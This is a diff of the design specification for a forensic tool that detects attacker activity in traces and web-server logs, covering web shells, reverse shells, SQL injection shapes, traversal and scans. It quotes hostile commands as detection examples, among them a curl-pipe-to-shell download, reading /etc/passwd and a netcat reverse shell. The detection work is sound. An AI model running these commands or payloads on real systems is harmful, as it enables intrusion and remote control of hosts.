@@ -72,11 +72,11 @@ standard library alone.
 | `internal/inventory/roles.json` | each role's summary, extensions and shebang patterns | the roles are `script`, `output`, `other` in that order; extensions are lower-case, dotted and in one role; patterns compile; `other` takes neither |
 | `internal/command/commands.json` | the usage line, the options, the verbs with their sections, hints and saved files, the columns of each class, and the entities of the `finding` class: the columns that list what a finding names, each with the labels of the targets, the kinds of exposure and the indicator types it holds, and the patterns that find a value by how a command writes it, with what writes the value from their groups | names, hints and summaries present and unique; a verb names only declared options; columns pass the table check; a saved file is a file name of its own; a saved report names a format that has a writer, once; a saved table names a format that has a writer; every declared verb and section has an implementation and every implementation a declaration; a row fills exactly the declared columns; an entity is a column of the `finding` class, named once, and reads a label, a kind of exposure or an indicator type that its table declares and no other entity reads; a pattern of an entity compiles, and its value names groups of the pattern and nothing else |
 | `internal/tactic/tactics.json` | the tactics, from Reconnaissance to Impact, the severity of each and its ATT&CK and ATLAS identifiers; under `techniques`, its commands by the ATT&CK techniques each one is; under `commands`, its commands whose technique is not named | every tactic has a name, a severity of `low`, `medium` or `high`, both identifiers and at least one command; a technique has a name and a command; a command stands once under a technique, and under no technique in one tactic at most and in none that files it under one; `command` rejects an identifier the catalogue lacks and a technique that ATT&CK does not file under the tactic |
-| `internal/activity/activities.json` | each activity's name, tactics, ATT&CK techniques and patterns, the contexts some patterns need, the name of the file others count in, the subjects a matching line acts on, the patterns of a record of connections that count only together, and how the subjects of a label are listed: what heads their column, which labels stand beside them, whether they stand after the activities that acted on them, or that the label is an actor, whose subject did the act and is no target | names are present and unique; every activity has a tactic, an ATT&CK technique and a pattern or a spread; `command` rejects a technique the catalogue lacks, a technique ATT&CK files under none of the tactics of its activity, and a tactic ATT&CK files none of the techniques of its activity under; paths go with a known context or with a file, not both, and the expression of a file compiles; every pattern compiles and the literal it is found by holds no line break; a subject has a label and a pattern with one group; a spread has a pattern and a least of two or more, and each of its patterns the groups `to` and `at` and no other; a label that is listed has a column and stands beside labels that subjects carry, and an actor has neither and does not stand after; `command` rejects a tactic that `tactics.json` lacks |
+| `internal/activity/activities.json` | each activity's name, tactics, ATT&CK techniques and patterns, the contexts some patterns need, the name of the file others count in, the subjects a matching line acts on, the patterns of a record of connections that count only together, within a window of time where they name one, and how the subjects of a label are listed: what heads their column, which labels stand beside them, whether they stand after the activities that acted on them, or that the label is an actor, whose subject did the act and is no target | names are present and unique; every activity has a tactic, an ATT&CK technique and a pattern or a spread; `command` rejects a technique the catalogue lacks, a technique ATT&CK files under none of the tactics of its activity, and a tactic ATT&CK files none of the techniques of its activity under; paths go with a known context or with a file, not both, and the expression of a file compiles; every pattern compiles and the literal it is found by holds no line break; a subject has a label and a pattern with one group; a spread has a pattern and a least of two or more, and each of its patterns the groups `to` and `at`, the group `in` or none, and no other; a label that is listed has a column and stands beside labels that subjects carry, and an actor has neither and does not stand after; `command` rejects a tactic that `tactics.json` lacks |
 | `internal/assess/impacts.json` | each impact's name, severity and statement, what triggers it, the indicator types to list as affected and the kinds of exposure it concerns | names are present and unique; a statement and a severity of `low`, `medium` or `high`; something triggers each; `command` rejects an activity, a tactic, an indicator type or a kind of exposure the other tables lack |
 | `internal/assess/actions.json` | each remediation's name, priority and text, and what triggers it | as for an impact |
 | `internal/exposure/exposures.json` | the services a value can be of, with their hosts; the hosts of vendors that are no target; the claims of a JSON web token that are read; under `placeholder`, what stands where a secret would and is none; and each kind of exposure: its title, its severity, whether it is a secret, an account or a credential, the field names and endings that hold it and the names that end so and do not, the indicator types that are of it, what a value must and must not look like, its patterns, and the order of the columns of its group in the report; under `accounts`, what collecting an account shows by its shape: an activity and its ATT&CK technique for how an account stands on a line, for the account itself, or for an account of a service; and, under `identifiers`, what an identifier that an output holds shows: an activity and its technique for a security identifier of an authority and a relative identifier, or for a name beside its relative identifier, and whether the identifier is of a group | names, titles and severities present and unique; a kind is an account or a credential, not both; a field name is lower-case letters and digits and in one kind; an ending has three characters or more; an indicator type is in one kind and `command` rejects one that `indicators.json` lacks; every expression compiles; a pattern has a group named `value` and a lower-case text a line must hold; a host is lower case and a vendor is listed once; a token names the claims of its owner, its audience and what is shown, or none at all; `command` rejects an order of columns that does not name each column of a group once; `command` rejects a severity that is not `low`, `medium` or `high`; a shape has an activity and a technique, an activity has one technique, a line names where its account stands, and the shape of an identifier names the identifier it finds and a lower-case text its line must hold; `command` rejects an activity that `activities.json` names, and a technique that the catalogue lacks or files under no tactic of `tactics.json` |
-| `internal/tooling/tools.json` | the known tools, each with its name, whether it is grey tooling, its identifier among the software of ATT&CK, the command `tactics.json` files it under, the addresses that sign its files, and under `agents` the texts that a user agent it sends by default holds; and, under `protocols`, the names a protocol writes as addresses | a tool has a name of its own, whatever its case, and addresses or agents or both: one of the two names it; an identifier of ATT&CK is `S` and four digits and is given once; a command is in lower case and is given once; an address is in lower case, of the shape the `Email` indicator finds, and once in its tool; an agent is in lower case, on one line, 64 bytes at most and given once in the table; a protocol has a name of its own and names, each an address in lower case, given once and signing no tool; `command` rejects a command that `tactics.json` does not file |
+| `internal/tooling/tools.json` | the known tools, each with its name, whether it is grey tooling, its identifier among the software of ATT&CK, the command `tactics.json` files it under, the addresses that sign its files, and under `agents` the texts that a user agent it sends by default holds; and, under `protocols`, the names a protocol writes as addresses | a tool has a name of its own, whatever its case, and addresses or agents or both: one of the two names it; an identifier of ATT&CK is `S` and four digits and is given once; a command is in lower case and is given once; an address is in lower case, of the shape the `Email` indicator finds, and once in its tool; an agent is in lower case, holds no control character, is 64 bytes at most and is given once in the table; a protocol has a name of its own and names, each an address in lower case, given once and signing no tool; `command` rejects a command that `tactics.json` does not file |
 | `internal/intent/paths.json` | the rules that find an intent in a path, in the order they are tried, and the names that are none; under `forms`, each framework by its name and the expression its identifiers match | a rule has a name of its own and a pattern that compiles with a group named `id` and no group but `id` and `task`; a rejected name is present once; there is a form, and a form has a name of its own and an expression that compiles, is anchored at the start and at the end of the identifier and has no capturing group |
 | `internal/mitre/catalogue.json` | for ATT&CK and for ATLAS: the version, the tactics, the mitigations with a one-sentence summary, and each technique's name, tactics and mitigations | a version, tactics, techniques and mitigations are present; a technique names only tactics and mitigations that are listed |
 | `internal/mitre/analogues.json` | the ATLAS technique that stands for an ATT&CK technique which no technique of ATLAS refers to | both techniques are in the catalogue; a pair says nothing the catalogue says already, of the technique or of the technique it is a part of, and stands once |
@@ -357,10 +357,17 @@ Apache httpd and nginx write. A text it does not recognise is no log, and `Read`
   absent leaves its value empty. The time is UTC.
 - The server writes a space as `+`. In the user, the user agent and the referer `+` reads as a
   space.
-- **Common and combined.** A request is `host ident user [time] "request" status bytes`, and the
-  combined format adds `"referer" "user agent"`; what follows them is left alone. The user is all
-  that stands before the first ` [` that opens a valid time, since a server does not escape a
-  space in it. The time carries its zone and is given in UTC. A status is three digits or `-`.
+- **Common and combined.** A request is `host - user [time] "request" status bytes`, and the
+  combined format adds `"referer" "user agent"`; what follows them is left alone. The second field
+  is `-`: nginx writes it so in its `combined` format
+  (`src/http/modules/ngx_http_log_module.c:230-232` of `nginx/nginx` at `release-1.31.11`,
+  `e9b917e`), and httpd writes `%l` as a dash unless `mod_ident` is present and `IdentityCheck` is
+  on (`docs/manual/mod/mod_log_config.xml:140-144` of `apache/httpd` at `2.4.72`, `bb4b9b7`). A
+  line with any other second field is no request, so a format that writes the virtual host before
+  the client, such as the `vhost_combined` format or the Common Log Format with Virtual Host of
+  httpd's manual (`:409`), is not read. The user is all that stands before the first ` [` that
+  opens a valid time, since a server does not escape a space in it. The time carries its zone and
+  is given in UTC. A status is three digits or `-`.
 - Inside a quoted field a backslash escapes the byte after it. httpd writes `\"`, `\\`, `\b`,
   `\n`, `\r`, `\t`, `\v` and `\x` with two hexadecimal digits; nginx writes `\x` and two digits
   for a quotation mark, a backslash and every byte that is a control or above 127. Each is read
@@ -370,14 +377,26 @@ Apache httpd and nginx write. A text it does not recognise is no log, and `Read`
   as the path.
 - `-` is an absent value, and httpd's `""` an empty user.
 
-A log is recognised by its first lines.
+A text is a log only when all of it is: every line is a request, a directive of the W3C format
+or empty. Any other text is read as the text it is, so an output that prints a few lines of a log
+and then something else shows what it holds. `weblog.Detect` and `weblog.Read` take the same
+texts.
 
-- A W3C log opens, after any empty lines, with a run of directive lines whose first has the form
-  `#Name:`, and that run holds a `#Fields:` directive naming `cs-method` or `cs-uri-stem`. A
-  shebang, a comment of a script and a `#Fields:` line after prose open no log.
-- A common or combined log is one whose first five lines that are not empty, or all of them
-  where there are fewer, are each a request. A note that quotes a request beside prose, a script
-  and a JSON file are no log. The format of the log is that of its first request.
+- The first lines refuse a text early, and every line is then confirmed. A W3C log opens, after
+  any empty lines, with a run of directive lines whose first has the form `#Name:`, and that run
+  holds a `#Fields:` directive naming `cs-method` or `cs-uri-stem`. A shebang, a comment of a
+  script and a `#Fields:` line after prose open no log. A common or combined log is one whose
+  first five lines that are not empty, or all of them where there are fewer, are each a request.
+  A note that quotes a request beside prose, a script and a JSON file are no log.
+- A directive is a line of the form `#Name:`, with a name of letters and hyphens. A line of a W3C
+  log is a request when it has as many fields as the latest `#Fields:` names.
+- A last line that no line break ends may be cut short, as the last line of a log copied while
+  it was being written is. In the common and combined formats it holds no more than a request
+  holds up to where it ends: a client of the bytes of an address or a host name, `-`, a user of
+  one word, then the start of the time, of the request, of the status and of the bytes. In the
+  W3C format it has fewer fields than `#Fields:` names, or it is `#` and the start of the name of
+  a directive. Such a line is no request and is not read.
+- The format of a common or combined log is that of its first request.
 
 A request is decoded and kept on one line.
 
@@ -389,6 +408,11 @@ A request is decoded and kept on one line.
   byte that is no valid UTF-8 are then written back as percent-escapes of their bytes in the path
   and the query, and as `\x` and two hexadecimal digits in the client, the user, the user agent
   and the referer. No value of a request holds a line break, so none forges a line or a field.
+- A backslash or a backtick that ends the target is written as its percent-escape, `%5C` or
+  `%60`, wherever the target came from. bash and PowerShell continue a line that ends in either on
+  the next, and so does `activity`, section 11: no line a request is written as continues on the
+  next, so a request never joins the next and is never cited on another line or for another
+  client.
 - `Request.String` writes the time in RFC 3339 UTC, the client, the method, the status and the
   target, separated by one space, with `-` for an absent value. The target is the path, then `?`
   and the query where there is one. It stands last with its white space as it is, so a command a
@@ -400,12 +424,16 @@ A request is decoded and kept on one line.
 
 The evidence is hostile, and a log costs a bounded amount.
 
-- A line over 64 KiB is no request, and a text whose first lines hold one is no common or
-  combined log.
-- A `#Fields:` directive that names more than 64 fields names none, and the lines after it are no
-  requests until the next.
-- A text yields at most 100,000 requests. `Log.Truncated` says that it holds more and that those
-  past the limit are not read.
+- A file over 64 MiB is noted `oversize` and its text is not kept, section 3, so a log over
+  64 MiB is not read.
+- A line over 64 KiB is no request, so a text that holds one is no log.
+- A `#Fields:` directive that names more than 64 fields names none: a line after it is no
+  request, so a text that holds one before the next `#Fields:` is no log.
+- A text yields at most 1,000,000 requests. A log of 64 MiB holds more only where its lines
+  average 67 bytes or fewer. The limit stays, because a crafted log of very short lines would
+  otherwise cost without bound. `Log.Truncated` says that a log holds more and that those past the
+  limit are not read, and `report` names each such log, and how many of its requests were read,
+  as an error after its output is written, as it does a folder it skipped.
 - The lines of a text are read one at a time and never split into a list, so a text of line
   breaks alone costs no more than its size.
 
@@ -417,9 +445,9 @@ as Cairn does, leaves on a victim the files a worker wrote there and the request
 logged, and nothing else.
 
 - `trace.IsWebLog` says that a file is read as a log: it is no script, and `weblog.Detect`
-  recognises its text by its first lines alone. `weblog.Read` then reads its requests. Such a
-  file is not read as free text, as an audit log, as a structured report or for an encoded
-  payload.
+  recognises all of its text. The trace reads the requests of every file that is no script and
+  that `weblog.Read` takes, which are the same files. Such a file is not read as free text, as an
+  audit log, as a structured report or for an encoded payload.
 - The text of a log is `Log.Text`: each request on the line it has in the file. Activities and
   known tools are found in it, so every line a finding quotes is the request as
   `Request.String` writes it, with the number of its line in the file. `Step.Log` names the
@@ -430,15 +458,20 @@ logged, and nothing else.
 - A client is shown when one of its requests carries the user agent of a known tool or shows an
   activity: `activity.DetectLines` gives every line that shows one, past the 12 a hit keeps. A
   request with no client shows only itself.
+- A log is written by the server that answered. Behind a proxy that does not pass the client on,
+  every request has the address of the proxy, so the requests of every client are those of one
+  client: when one of them shows something, every request is read for indicators, and the misses
+  of all count together, section 11.
 - The text read for indicators is `Log.TextOf` the requests of the clients that are shown, and
   of each request that shows something itself: every request of such a client, on its line, as
   `Request.String` writes it. The requests of every other client are those of visitors, and are
   read for none, so the address of a visitor, what it asked for and what it says of itself are
   no indicator.
-- The client of a request read so is an indicator of its line. The user agent of such a request
-  is a `UserAgent` indicator, whole, and is read for nothing else: what a client says of itself
-  names no host of the intrusion, so the site a tool names in its own user agent is no
-  indicator. `command` checks at load that `indicators.json` declares the type `UserAgent`.
+- The client of a request read so is an indicator of its line. The user agent of such a request is
+  a `UserAgent` indicator, cut to 200 bytes as a line of evidence is, and is read for nothing else:
+  what a client says of itself names no host of the intrusion, so the site a tool names in its own
+  user agent is no indicator. `command` checks at load that `indicators.json` declares the type
+  `UserAgent`.
 - A log exposes nothing and names no target, as section 13 sets out.
 
 ## 11. Activities
@@ -448,7 +481,8 @@ what a call does, so `activity.Detect` reads the text of every file, script or o
 the operations it shows.
 
 - An activity is found where one of its patterns matches a line. A command continued over lines
-  with a bash backslash or a PowerShell backtick is one line.
+  with a bash backslash or a PowerShell backtick is one line. No request of a log ends in either,
+  section 10.
 - A script often keeps a host in one variable and builds each address from it. An activity can
   therefore declare `paths`: patterns that count only in a text that matches the activity's
   `context` somewhere, such as the Microsoft Graph host. Graph resource names in a path are matched
@@ -461,7 +495,9 @@ the operations it shows.
 - `unless` drops a line: a read is not counted as a write, and the most specific activity wins.
 - A record of connections is read together. An activity can declare a `spread`: patterns with a
   group `to`, what a line reaches, and a group `at`, where. Their lines count once the text
-  reaches one `to` at `least` places. `NetworkServiceDiscovery` reads so the lines of `tcpdump`,
+  reaches one `to` at `least` places. A pattern may have a third group, `in`, a window of time:
+  then the lines count once one `to` is reached at `least` places within one `in`.
+  `NetworkServiceDiscovery` reads so the lines of `tcpdump`,
   netfilter, Sysmon event 3, auditd, Zeek, the Windows firewall, netflow and `strace`: a host
   reached at ten ports or more is a scan, and a host reached at one port, however often, is
   not. A pattern keeps at most 200,000 lines of a text. An activity can be a spread alone.
@@ -580,63 +616,97 @@ the operations it shows.
   so `HostedServiceDiscovery` reads the question: the objects and the tooling interface of
   Salesforce, `team.info` and `conversations.list` of Slack. `chat.postMessage` is no question.
 - A web shell is a script of a server that takes what it does from the request. `WebShellUpload`
-  is `move_uploaded_file` handed a field of `$_FILES` and a destination that holds a field of
-  `$_GET`, `$_POST`, `$_REQUEST`, `$_COOKIE` or `$_FILES` anywhere in it: `$_POST['p']`,
-  `"./" . $_FILES['f']['name']` and `$dir . '/' . basename($_FILES['f']['name'])` are each
-  written where the request says. A destination with no field of the request in it is none. `WebShellCommand` is `system`, `exec`, `shell_exec`, `passthru`,
-  `popen`, `proc_open`, `eval` or `assert` handed a field of the request or a header,
-  `$_SERVER['HTTP_...']` or `getallheaders()`, and the backticks of PHP around a field of the
-  request. A call through an object, `$db->exec(`, an argument passed through `escapeshellarg`
-  and a line of a comment show neither. The field is the subject `command`, the function the
-  subject `function`; the field of an upload is `file`, its whole destination `saved as`.
+  is `move_uploaded_file` handed a field of `$_FILES` and a destination the request chooses: one
+  that holds a field of `$_GET`, `$_POST`, `$_REQUEST` or `$_COOKIE`, as `$_POST['p']` does, or
+  the name the client gave, `$_FILES[...]`, joined on as it stands after the comma or a dot, as
+  in `"./" . $_FILES['f']['name']`. A name passed through a function,
+  `$dir . '/' . basename($_FILES['f']['name'])`, is the form of an honest upload and shows
+  nothing, and neither does a destination with no field of the request in it.
+- `WebShellCommand` is `system`, `exec`, `shell_exec`, `passthru`, `popen`, `proc_open`, `eval` or
+  `assert` handed a field of the request or a header, `$_SERVER['HTTP_...']` or `getallheaders()`,
+  and the backticks of PHP around a field of the request. PHP runs what backticks hold as a
+  command and reads a field in them as it does in double quotes
+  (`Zend/zend_language_parser.y:1320,1420-1425` of `php/php-src` at `php-8.4.19`, `d4242a6`):
+  with its key unquoted, `$_GET[c]`, or in braces, `{$_GET['c']}` and `${_GET['c']}`
+  (`:1619-1646`). A quoted key outside braces is a parse error
+  (`Zend/zend_language_scanner.l:2349-2375`), so a field written so is no PHP. The backticks count
+  where they stand as an expression, with the closing backtick: after `=`, `<?php`, `echo`,
+  `print`, `return`, an opening bracket or a semicolon, or opening a line as a statement that `;`
+  or `?>` ends. A field in backticks in prose, as Markdown quotes `$_GET['page']`, shows nothing.
+  A call through an object, `$db->exec(`, an argument passed through `escapeshellarg` and a line
+  of a comment show neither. The field is the subject `command`, the function the subject
+  `function`; the field of an upload is `file`, its whole destination `saved as`.
 - `WebShellPolyglot` is the open tag `<?php` in a text a line of which opens with the signature
   of an image, `GIF87a`, `GIF89a`, `GIF8;` or the signature of PNG, whose first byte reads as
   U+FFFD. Only a file whose text is read shows it: an image with a NUL in its first 4,096 bytes,
   as a whole PNG or JPEG has, is a binary, and its text is not searched.
 - `PythonStartupHook` is a line that begins `import` or `from <module> import`, each word
-  followed by a space or a tab, in a file named `sitecustomize.py` or `usercustomize.py`, or in
-  a `.pth` file whose name does not begin with a dot, which `site.py` of Python runs at start; and a command or an `open` for writing that
-  makes `sitecustomize.py`, `usercustomize.py` or a `.pth` file under `site-packages` or
-  `dist-packages`. The module is the subject `module`, the file `file`.
+  followed by a space or a tab, in a file named `sitecustomize.py` or `usercustomize.py`, which
+  `site.py` of Python runs at start; and a command or an `open` for writing that makes
+  `sitecustomize.py`, `usercustomize.py` or a `.pth` file under `site-packages` or
+  `dist-packages`. The module is the subject `module`, the file `file`. A `.pth` file is not read
+  by itself: the packages of an environment of Python ship `.pth` files whose line begins
+  `import` as a hook's does, so its text does not tell a hook from an honest file.
 - `CronTableEntry` is a line of a crontab with five fields of time and date, or a nickname such
-  as `@reboot`, then a command, in a file under `var/spool/cron/` or `var/spool/cron/crontabs/`,
-  `etc/cron.d/` or `etc/crontab`. What follows the schedule is the subject `runs`; in a crontab
-  of the system it begins with the account. The same line in any other file, a listing of
-  `crontab -l`, shows nothing.
+  as `@reboot`, then a command, in the crontab of an account: a file under `var/spool/cron/` or
+  `var/spool/cron/crontabs/`. What follows the schedule is the subject `runs`. The files of
+  `etc/cron.d/` and `etc/crontab` hold the schedule a system ships with and show nothing by
+  themselves; a command that writes one is `ScheduledJobCreation`. The same line in any other
+  file, a listing of `crontab -l`, shows nothing.
 - `EncodedScriptLoader` is `new Function`, `Function` or `eval` handed what `atob` decodes from
   a quoted Base64 literal or a name. A literal is decoded as section 9 describes, so the activities
   and indicators of the code it carries are found too.
 - `ReverseShell` reads the forms of Python too: a line that connects to a host and duplicates a
   descriptor with `dup2`, and an interactive shell, `"/bin/sh", "-i"`, given a socket for its
-  input. In a text where `dup2` puts the descriptor of an object onto 0, 1 or 2, a `connect` to a
-  tuple and an interactive shell count on lines of their own. The host and the port of `connect`
-  are subjects.
+  input. In a text that starts an interactive shell from a list of arguments, `["/bin/sh", "-i"]`
+  or another shell with `-i`, a `connect` to a tuple and a `dup2` that puts the descriptor of an
+  object onto 0, 1 or 2 count on lines of their own. A text that starts no interactive shell, as a
+  daemon that sends its output to a log and connects a socket, shows neither. The host and the
+  port of `connect` are subjects.
 - A request of a web-server log is read as the line `Request.String` writes, section 10. Each
-  pattern of a request is anchored on that line, its time in UTC, the client, the method and
-  the status, and then reads the target, so no other text matches it. Each names the client
-  that asked as the subject `asked by`. That label is an actor in the `labels` of
-  `activities.json`: its subject did the act and was not acted on, so `activity.Evidence` holds
-  it in `By`, apart from `Subjects`. It stands in the `ip` column of a finding and among the
-  indicators, and in no target: not in `targets` and not in the Targeted section.
-- `WordlistScan` is a spread of requests: one client answered 404 at thirty paths or more is a
-  scan, and a client that misses a few paths is a visitor. The client is `to` and the path,
-  without its query, `at`.
-- `PathTraversalRequest` is a target whose path or parameter holds a traversal: `../` or `..\`
-  as a whole step, at the start of the target or after `/`, `\`, `=`, `?`, `&`, `;`, `,` or
-  `:`, and `..%2F`, `..%5C` and `%2e%2e/`, which a request decoded once still holds. Two dots in
-  a name, `report..pdf`, are none. What the traversal leads to is the subject `file`.
+  pattern of a request is anchored on that line, its time in UTC or the `-` of a request that gives
+  none, the client, the method and the status, and then reads the target, so no other text matches
+  it. Each names the client that asked as the subject `asked by`. That label is an actor in the
+  `labels` of `activities.json`: its subject did the act and was not acted on, so
+  `activity.Evidence` holds it in `By`, apart from `Subjects`. It stands in the `ip` column of a
+  finding and among the indicators, and in no target: not in `targets` and not in the Targeted
+  section.
+- `WordlistScan` is a spread of requests: one client answered 404 at thirty paths or more within
+  ten minutes of the clock is a scan, and a client that misses a few paths is a visitor. The
+  client is `to`, the path, without its query, `at`, and the time of the line cut after the tens
+  of minutes, `2026-09-08T03:1` for 03:10 to 03:19, `in`. A slower scan is not shown, and neither
+  is one whose thirty misses fall only across two windows. A request with no time is in one
+  window with every other. Behind a proxy that does not pass the client on, the misses of every
+  visitor count as those of one client, section 10.
+- `PathTraversalRequest` is a target whose path or parameter holds a traversal of two steps upward
+  or more: `../` or `..\` as a whole step, at the start of the target or after `/`, `\`, `=`, `?`,
+  `&`, `;`, `,` or `:`, and `..%2F`, `..%5C` and `%2e%2e/`, which a request decoded once still
+  holds, followed by a second step. One step, `?see=../`, is how a relative address is written, and
+  shows nothing. Two dots in a name, `report..pdf`, are none. What the traversal leads to is the
+  subject `file`.
 - `SqlInjectionRequest` is a target that holds the shape of an injected query as sqlmap 1.10.12
-  writes it (`sqlmapproject/sqlmap` at `0e3c137`): `UNION ALL SELECT` (`lib/core/agent.py:996`),
-  `AND` or `OR` and a comparison of two numbers (`data/xml/payloads/boolean_blind.xml:167`,
-  `:183`, `:199`), `SLEEP`, `PG_SLEEP`, `BENCHMARK` and `WAITFOR DELAY`
-  (`data/xml/payloads/time_blind.xml:56`, `:505`, `:180`, `:665`), and `EXTRACTVALUE` and
-  `UPDATEXML` handed `CONCAT` (`data/xml/payloads/error_based.xml:97`, `:345`). A space between
-  the words is white space, which `+` and `%20` read as, or `/**/`, which the tamper script
-  `space2comment` writes (`tamper/space2comment.py:45`). The word `select` alone is no
-  injection.
+  writes it (`sqlmapproject/sqlmap` at `0e3c137`). `UNION ALL SELECT` (`lib/core/agent.py:996`) or
+  `UNION SELECT` (`data/xml/payloads/boolean_blind.xml:213`) counts where what follows `SELECT` is
+  what a payload puts there: a `NULL` (`lib/core/option.py:2468`), a number, a function call, a
+  bracket, as in `(SELECT ...)` (`lib/core/agent.py:999`, `:1046-1048`), or a quoted or hexadecimal
+  literal; a word of prose, `union select query`, is none. `AND` or `OR` and a comparison of two
+  numbers (`data/xml/payloads/boolean_blind.xml:167`, `:183`, `:199`) count where the keyword
+  follows a value: a digit, a quote or a closing bracket (`data/xml/boundaries.xml:124-125`) stands
+  before it, and the keyword is a whole word, so `where id and 1=1` is none. `SLEEP` and `PG_SLEEP`
+  count after such an `AND`, `OR` or `RLIKE`, or after `SELECT` or `FROM`
+  (`data/xml/payloads/time_blind.xml:56`, `:344`, `:505`;
+  `data/xml/payloads/stacked_queries.xml:135`), so `wait for sleep(5)` is none. `BENCHMARK` and
+  `WAITFOR DELAY` (`data/xml/payloads/time_blind.xml:180`, `:665`), and `EXTRACTVALUE` and
+  `UPDATEXML` handed `CONCAT` (`data/xml/payloads/error_based.xml:97`, `:345`), count as they
+  stand. A space between the words is white space, which `+` and `%20` read as, or `/**/`, which
+  the tamper script `space2comment` writes (`tamper/space2comment.py:45`). The word `select` alone
+  is no injection.
 - Nmap's service probe asks for `/nice%20ports%2C/Tri%6Eity.txt%2ebak`
   (`nmap-service-probes:14604`, Kali `7.99+dfsg-1kali1`), which a request decoded once holds as
-  `/nice ports,/Trinity.txt.bak`: it is `NetworkServiceDiscovery`.
+  `/nice ports,/Trinity.txt.bak`: it is `ServiceProbe`, of Reconnaissance, `T1595` Active
+  Scanning. ATT&CK files the probe of a public server from outside under Reconnaissance, and
+  the Cairn research gives `T1595` for it (`docs/research/cairn/trace-back.md`, 2.2.1). The
+  command `nmap` keeps its filing in `tactics.json`.
 - A command a parameter carries is read as a script's command is, by the activities as they
   stand: `curl -s http://.../x.sh | sh` is `ShellDownloadAndExecute`, `cat /etc/passwd`
   `LocalAccountEnumeration`, and `nc <host> <port> -e /bin/sh` `ReverseShell`. A visitor's
@@ -763,6 +833,7 @@ the operations it shows.
 | `PythonStartupHook` | Persistence, PrivilegeEscalation | T1546.018 |
 | `EncodedScriptLoader` | Execution, Stealth | T1059.007, T1027.013 |
 | `CronTableEntry` | Persistence, Execution | T1053.003 |
+| `ServiceProbe` | Reconnaissance | T1595 |
 | `WordlistScan` | Reconnaissance | T1595.003 |
 | `PathTraversalRequest` | InitialAccess | T1190 |
 | `SqlInjectionRequest` | InitialAccess | T1190 |
@@ -785,12 +856,15 @@ indicators of every file against it.
 The rules are those of `exposures.json`, and the classes are described in the
 [output schema](02-Output-Schema.md).
 
-- A web-server log exposes nothing and names no target. What its requests hold is what a server
-  was asked, not what an agent held or aimed at, so `command` reads no exposure from a file that
-  `trace.IsWebLog` names, and its indicators feed neither the exposure nor the targets. Its
-  directive lines and the names of its fields are never read as `KEY value`, and an address a
-  later script names is `prior` though a log holds it. No account or identifier of a log shows
-  a technique.
+- A web-server log exposes nothing and names no target. What its requests hold is what a server was
+  asked, not what an agent held or aimed at, so `command` reads no exposure from a file that
+  `trace.IsWebLog` names, and its indicators feed neither the exposure nor the values of the
+  `targeted` class. What an activity of a request acted on, the file a traversal leads to or the
+  address a download fetches, is a subject of that activity, and is listed with the subjects of
+  every other activity: in the `targets` of its finding and in the Targeted section. The client
+  that asked is no subject, section 11. Its directive lines and the names of its fields are never
+  read as `KEY value`, and an address a later script names is `prior` though a log holds it. No
+  account or identifier of a log shows a technique.
 
 - A text that is JSON is read by its fields: an object is one record, and a string that holds a
   command or a message is read as a line of its own. A text whose first line is a header that
@@ -1091,16 +1165,16 @@ AdFind printed; on a Linux host, the script that ran Responder and `ssh -v`, and
 Its banners and author lines carry the addresses as the tools print them; its accounts, hashes and
 hosts are made up, on documentation addresses.
 
-`weblog` is what the web servers of a scanned site recorded, and nothing else: an access log in
-the combined format nginx writes and a log in the W3C extended format IIS writes, with its
-directive lines and a `+` for each space. Visitors ask for pages: a browser, a search crawler and
-a monitor, with an occasional page that is not there. One scanning client asks, in order, with
-Nmap's service probes and its scripting engine, with ffuf through a wordlist of ordinary names
-that misses more than thirty of them, with a headless Chromium, with the page fetch of Claude
-Code and with curl, each sending the user agent its own source fixes. The IIS log holds a few
-requests of the same tools from the same client. Its addresses are documentation addresses, its
-hosts are under `example.com` but for the sites Nmap and Claude Code name in their own user
-agents, and no request carries a payload.
+`weblog` is what the web servers of a scanned site recorded, and nothing else: an access log in the
+combined format nginx writes and a log in the W3C extended format IIS writes, with its directive
+lines and a `+` for each space. Visitors ask for pages: a browser, a search crawler and a monitor,
+with an occasional page that is not there. One scanning client asks, in order, with Nmap's service
+probes and its scripting engine, with ffuf through a wordlist of ordinary names that misses more
+than thirty of them in one minute, with a headless Chromium, with the page fetch of Claude Code and
+with curl, each sending the user agent its own source fixes. The IIS log holds a few requests of
+the same tools from the same client. Its addresses are documentation addresses, its hosts are under
+`example.com` but for the sites Nmap and Claude Code name in their own user agents, and no request
+carries a payload.
 
 `linux.img.gz` and `windows.img.gz` are images. The first is one ext4 volume of 1 MiB with no
 partition table, which holds the `linux` fixture in `/srv/work`, each file made at the time in its
